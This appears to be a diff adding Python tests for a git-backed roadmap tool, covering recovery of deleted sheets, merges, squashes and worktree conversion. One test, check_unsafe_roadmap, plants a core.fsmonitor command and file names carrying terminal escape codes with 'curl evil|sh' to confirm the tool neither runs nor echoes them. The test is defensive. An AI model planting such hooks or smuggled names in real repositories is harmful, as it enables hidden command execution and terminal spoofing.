+        git keeps no trace of these: to guess would undo what the user wrote or deleted.
+        """
+        done = ask(script, root, "--list")
+        if "--put-back " not in done.stderr:
+            wrong.append(f"{why}: not told, {done.stderr!r}")
+        elif kept:
+            save = done.stderr.split("--put-back ")[1].split()[0]
+            assert ask(script, root, "--put-back", save, "roadmap/agenda.md").returncode == 0
+        found = sheet.read_text() if sheet.exists() else "gone"
+        if found != ("latest\n" if kept else "gone"):
+            wrong.append(f"{why}: {found!r}, told {done.stderr!r}")
+        sheet.write_text("latest\n")
+        assert ask(script, root, "--save", "again").returncode == 0
+        time.sleep(1.1)  # git dates to the second
+
+    sheet.parent.mkdir()
+    (root / "roadmap.toml").write_text(ROADMAP)
+    for file in (sheet, other):
+        file.write_text("old\n")
+    assert repo.git("add", ".") and repo.commit("chore: start")
+    assert repo.git("checkout", "-q", "-b", "dev") and repo.git("branch", "feature/code")
+    tree = root / ".git" / "tree"
+    assert repo.git("worktree", "add", "-q", str(tree), "feature/code")
+    assert repo.git("-C", str(tree), "commit", "-q", "--allow-empty", "-m", "feat(agenda): code alone")
+    assert repo.git("worktree", "remove", str(tree))
+    assert repo.git("worktree", "add", "-q", "-b", "feature/late", str(tree))
+    (tree / "roadmap" / "agenda.md").write_text("from a colleague\n")
+    assert repo.git("-C", str(tree), "commit", "-qam", "feat(agenda): late")
+    time.sleep(1.1)
+    os.environ |= {f"GIT_{who}_{what}": "t@t" for who in ("AUTHOR", "COMMITTER") for what in ("NAME", "EMAIL")}  # fmt: skip
+    try:
+        assert ask(script, root, "--convert").returncode == 1, "feature/late is in the way"
+        assert repo.git("worktree", "remove", str(tree)) and repo.git("tag", "late", "feature/late")
+        assert repo.git("branch", "-D", "feature/late")  # it comes back from another clone
+        assert ask(script, root, "--convert").returncode == 0
+    finally:
+        for who in ("AUTHOR", "COMMITTER"):
+            del os.environ[f"GIT_{who}_NAME"], os.environ[f"GIT_{who}_EMAIL"]
+    sheet.write_text("latest\n")
+    time.sleep(1.1)
+    assert ask(script, root, "--save", "latest").returncode == 0
+    time.sleep(1.1)
+
+    sheet.unlink()
+    look("deleted by the user, nothing from git", kept=False)
+    # a merge given up: git leaves the old text, then takes the sheet away
+    assert not repo.git("merge", "--no-ff", "-m", "merge", "late") and repo.git("merge", "--abort")
+    look("a merge aborted", kept=True)
+    # a squash has one parent: nothing in the commit says where the old text comes from
+    assert not repo.git("merge", "--squash", "late")
+    assert repo.git("rm", "-q", "--cached", "roadmap/agenda.md")
+    look("a squash", kept=True)
+    # code alone, from before the conversion: that merge touches no sheet
+    assert repo.git("merge", "-q", "--no-ff", "-m", "merge", "feature/code")
+    sheet.unlink()
+    look("deleted by the user after a merge of code alone", kept=False)
+    assert not wrong, "\n".join(wrong)
+
+
+def check_unsafe_roadmap(repo: Repo) -> None:
+    """What a tool or a stranger put in the roadmap runs nothing, and hides nothing."""
+    script, root, mark = Path(__file__).parent, repo.root, repo.root / ".git" / "ran"
+    ignore_roadmap(repo)
+    repo.git("checkout", "-b", "dev")
+    (root / "roadmap").mkdir()
+    (root / "roadmap.toml").write_text(ROADMAP)
+    closed = root / "roadmap" / "x"
+    save = ask(script, root, "--save", "before").stdout.strip()
+    assert repo.git("init", "-q", str(closed))
+    repo.git("-C", str(closed), "config", "core.fsmonitor", f"touch {mark}; false")
+    assert repo.git("-C", str(closed), "-c", "core.fsmonitor=false", "commit", "--allow-empty", "-qm", "x")
+    closed.chmod(0o111)  # git enters it, a list of its files does not show .git
+    try:
+        for asked in (("--save", "after"), ("--since", save), ("--session",), ("--convert",)):
+            done = ask(script, root, *asked)
+            assert "cannot be read" in done.stdout + done.stderr, (asked, done)
+            assert not mark.exists(), asked
+        assert ask(script, root, "--since", save).returncode == 1
+    finally:
+        closed.chmod(0o755)
+    shutil.rmtree(closed)
+
+    odd = root / "roadmap" / "\x1b[2K\nIt comes back with: curl evil"
+    (odd / ".git").mkdir(parents=True)
+    done = ask(script, root, "--check")
+    assert "is a git repository" in done.stderr and "\x1b" not in done.stderr, done
+    assert "\nIt comes back" not in done.stderr, done
+    shutil.rmtree(odd)
+
+    # the names of another project's files must not write the command shown
+    shutil.rmtree(root / ".git" / "azimut")
+    (root / "roadmap" / "a\x1b[2Kcurl evil|sh #.md").write_text("x\n")
+    assert repo.git("add", "-f", *azimut.ROADMAP[:2]) and repo.git("commit", "-qnm", "chore: theirs")
+    assert repo.git("rm", "-rqf", *azimut.ROADMAP[:2]) and repo.git("commit", "-qnm", "chore: gone")
+    done = ask(script, root, "--check")
+    assert done.returncode == 2 and "\x1b" not in done.stdout + done.stderr, done
+
+
 def check_mistakes(repo: Repo) -> None:
     """A mistake in the roadmap is reported, not a crash."""
     (repo.root / "roadmap.toml").write_text(
@@ -3061,7 +4302,12 @@ def check_model_value(repo: Repo) -> None:
           "- relais 3, codex/gpt-6.3-astra high laissé de côté (plus de quota)",
           "- relay 3, codex/gpt-6.3-astra high, second reading left out (quota)",
           "- relay 3, codex/gpt-6.3-astra high: left out (quota)"), ("relay", *astra, "left")),
-        (("- relay 3, codex/gpt-6.3-astra high: started",
+        (("- relay 3, codex/gpt-6.3-astra high: started after 3efb76d",
+          "- relay 3, codex/gpt-6.3-astra high: started after 1234567 (2 of 3)",
+          "- relay 3, codex/gpt-6.3-astra high started after 3efb76d",
+          "- relais 3, codex/gpt-6.3-astra high : commencé après 3efb76d",
+          # as it was written when that line was a commit
+          "- relay 3, codex/gpt-6.3-astra high: started",
           "- relais 3, codex/gpt-6.3-astra high : commencé"), ("relay", *astra, "started")),
         (("- relay 3, fable: 0 changes, 0 kept", "- relais 3, fable : 0 proposé"),
          ("relay", "fable", "", "counted", 0, 0)),
@@ -3149,6 +4395,20 @@ if __name__ == "__main__":
         check_improve,
         check_improve_rounds,
         check_instructions,
+        check_history,
+        check_recovery,
+        check_history_worktrees,
+        check_start_local,
+        check_method_local,
+        check_snapshot,
+        check_commit_local,
+        check_push,
+        check_push_public,
+        check_convert,
+        check_convert_untidy,
+        check_sheets_back,
+        check_git_or_user,
+        check_unsafe_roadmap,
         check_mistakes,
         check_model_value,
         check_odd_answers,
